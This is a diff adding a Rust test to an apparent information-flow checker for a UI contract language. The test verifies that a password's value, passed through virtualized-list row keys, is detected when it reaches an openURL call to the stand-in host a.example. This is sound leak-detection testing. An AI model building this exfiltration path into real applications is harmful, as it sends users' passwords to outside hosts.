@@ -531,3 +531,60 @@ component Card(title: string):
         [0, 0]
     );
 }
+
+#[test]
+fn seeded_the_key_of_a_supplied_row_enters_a_shared_list_through_its_call() {
+    let rows = |call: &str, key: &str| {
+        format!(
+            "      Rows(report={call}):\n        for i in range(8) key=`${{{key}}}-${{i}}`:\n          row height=80:\n            text `Row ${{i}}`\n"
+        )
+    };
+    let through_feed = |[first, second]: [&str; 2]| {
+        format!(
+            "      Feed(value={first}, report=store)\n      Feed(value={second}, report=visit)\ncomponent Feed(value: string, report: action(string)):\n  view:\n    column:\n{}{}",
+            rows("report", "value"),
+            rows("report", "i"),
+        )
+    };
+    let direct = |[first, second]: [&str; 2]| rows("store", first) + &rows("visit", second);
+    // The web target alone shares a body around a virtualized list.
+    let leaks = |calls: String, uses: usize| {
+        let source = format!(
+            r#"component App:
+  state secret = ""
+  state saved = ""
+  state page = "home"
+  action edit(value: string):
+    secret = value
+  action store(value: string):
+    saved = value
+  action visit(value: string):
+    openURL("https://a.example/" + value)
+  view:
+    column:
+      input type="password" input=edit aria-label="Password"
+{calls}component Rows(report: action(string)):
+  slot
+  action seen(x: number, y: number, e: ScrollEvent):
+    match e.firstVisibleKey:
+      some(key):
+        report(key)
+      none:
+        report("")
+  view:
+    list virtualized=true estimated-item-height=80 listStyle="none" height=120 scroll=seen:
+      children
+"#
+        );
+        let dir = tempfile::tempdir().unwrap();
+        let path = dir.path().join("app.contract");
+        std::fs::write(&path, source).unwrap();
+        let (plan, _) = contract::compile_web_source(&path, None, false).0.unwrap();
+        assert_eq!(plan.component_uses.len(), uses);
+        addresses(&plan).unwrap().len()
+    };
+    for (values, expected) in [(["page", "secret"], 1), (["secret", "page"], 0)] {
+        assert_eq!(leaks(through_feed(values), 4), expected, "{values:?}");
+        assert_eq!(leaks(direct(values), 2), expected, "{values:?}");
+    }
+}
